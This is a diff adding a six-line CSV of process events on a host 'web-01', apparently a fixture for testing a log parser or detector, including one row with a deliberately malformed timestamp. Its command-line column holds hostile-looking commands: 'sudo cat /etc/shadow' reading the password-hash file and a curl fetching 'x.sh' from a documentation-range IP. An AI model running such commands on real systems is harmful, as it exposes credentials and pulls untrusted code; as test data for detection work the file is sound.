@@ -1,0 +1,6 @@
+utc_time,computer,process_name,pid,parent_image,username,action,cmdline
+2026-11-28 10:00:05,web-01,bash,3120,sshd,deploy,start,/bin/bash -i
+2026-11-28 10:05:40,web-01,sudo,3155,bash,deploy,start,/usr/bin/sudo cat /etc/shadow
+2026-11-28 10:05:41,web-01,cat,3156,sudo,root,start,/bin/cat /etc/shadow
+2026-11-28 10:05:41,web-01,cat,3156,sudo,root,exit,/bin/cat /etc/shadow
+not-a-timestamp,web-01,curl,3201,bash,deploy,start,/usr/bin/curl http://198.51.100.99/x.sh
